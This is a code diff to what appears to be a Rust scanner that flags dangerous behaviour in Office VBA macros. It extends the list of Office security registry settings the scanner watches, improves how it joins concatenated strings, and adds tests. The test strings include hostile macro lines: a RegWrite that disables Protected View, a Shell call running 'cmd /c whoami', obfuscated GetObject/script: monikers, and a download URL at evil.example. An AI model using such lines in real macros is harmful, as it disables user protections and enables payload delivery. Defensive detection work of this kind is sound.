@@ -61,7 +61,7 @@ impl Line {
                     false
                 }
                 Token::Mark('&' | '+') => {
-                    let text = at > 0 && matches!(self.tokens[at - 1], Token::Text(_));
+                    let text = at > 0 && self.ends_with_literal(at - 1);
                     text || (!beside && !out.is_empty())
                 }
                 Token::Mark('(') => joining,
@@ -69,6 +69,35 @@ impl Line {
             };
         }
         out
+    }
+    /// True when tokens ending at `end` are a string literal or parenthesized literal concatenation
+    /// (never a function call like `Format(x, "mm")`).
+    fn ends_with_literal(&self, end: usize) -> bool {
+        if matches!(self.tokens[end], Token::Text(_)) {
+            return true;
+        }
+        if self.tokens[end] != Token::Mark(')') {
+            return false;
+        }
+        let mut depth = 0usize;
+        let mut saw_text = false;
+        for idx in (0..=end).rev() {
+            match &self.tokens[idx] {
+                Token::Mark(')') => depth += 1,
+                Token::Mark('(') => {
+                    depth = depth.saturating_sub(1);
+                    if depth == 0 {
+                        let preceded_by_word =
+                            idx > 0 && matches!(self.tokens[idx - 1], Token::Word(_));
+                        return saw_text && !preceded_by_word;
+                    }
+                }
+                Token::Text(_) => saw_text = true,
+                Token::Mark('&' | '+') => {}
+                _ => return false,
+            }
+        }
+        false
     }
 }
 fn lines(source: &str) -> Vec<Line> {
@@ -436,8 +465,12 @@ pub fn review(source: &str) -> Vec<Finding> {
             if [
                 "accessvbom",
                 "vbawarnings",
-                "\\trusted locations",
+                "trusted locations",
                 "disableinternetfilesinpv",
+                "disableattachmentsinpv",
+                "disableunsafelocationsinpv",
+                "blockcontentexecutionfrominternet",
+                "vbaoff",
             ]
             .iter()
             .any(|t| text.contains(t))
@@ -553,18 +586,23 @@ pub fn review(source: &str) -> Vec<Finding> {
             save.get_or_insert(at);
             found.add("macro-files", Medium, "Creates or changes a file", at);
         }
+        if line.says("createobject") || line.says("getobject") {
+            for text in line.texts() {
+                let trimmed = text.trim_start();
+                if trimmed.starts_with("new:") || trimmed.starts_with("script:") {
+                    found.add(
+                        "macro-dynamic-code",
+                        Medium,
+                        "Uses another program, but works out which one as it runs",
+                        at,
+                    );
+                }
+            }
+        }
         for word in ["createobject", "getobject"] {
-            // CreateObject("Scripting.Dictionary") can be read. CreateObject(x) or moniker CLSID/scriptlet instantiation can't.
+            // CreateObject("Scripting.Dictionary") can be read. CreateObject(x) can't.
             for token in line.after_all(word) {
-                let dynamic = match token {
-                    Token::Word(_) => true,
-                    Token::Text(t) => {
-                        let lower = t.trim_start().to_ascii_lowercase();
-                        lower.starts_with("new:") || lower.starts_with("script:")
-                    }
-                    _ => false,
-                };
-                if dynamic {
+                if matches!(token, Token::Word(_)) {
                     found.add(
                         "macro-dynamic-code",
                         Medium,
@@ -796,6 +834,14 @@ mod tests {
                 .iter()
                 .any(|(r, _, _)| r == "macro-dynamic-code")
         );
+        assert!(
+            found("Set o = GetObject(\"n\" & \"ew:72C24DD5-D70A-438B-8A42-98424B88AFB8\")")
+                .iter()
+                .any(|(r, _, _)| r == "macro-dynamic-code")
+        );
+        assert!(blocks(
+            "w.RegWrite \"HKCU\\Software\\Microsoft\\Office\\16.0\\Excel\\Security\\ProtectedView\\DisableAttachmentsInPV\", 1"
+        ));
         assert!(found("Shell \"  \"\"cmd\"\" /c whoami\"")
             .iter()
             .any(|(r, _, _)| r == "macro-runs-program"));
@@ -820,6 +866,12 @@ mod tests {
                 ("old.example.net", Some(7)),
             ]
         );
+        // Parenthesized string concatenations join for threat-intel matching, while function calls stay apart.
+        assert!(
+            super::spoken("u = (\"https://evil\") & (\".example/drop\")")
+                .contains("https://evil.example/drop")
+        );
+        assert!(!super::spoken("f = Format(x, \"mm\") & \".pdf\"").contains("mm.pdf"));
         // An object fetched from an address isn't a program's name.
         assert!(super::spoken("GetObject(\"script:evil.example\")").contains("evil.example"));
     }
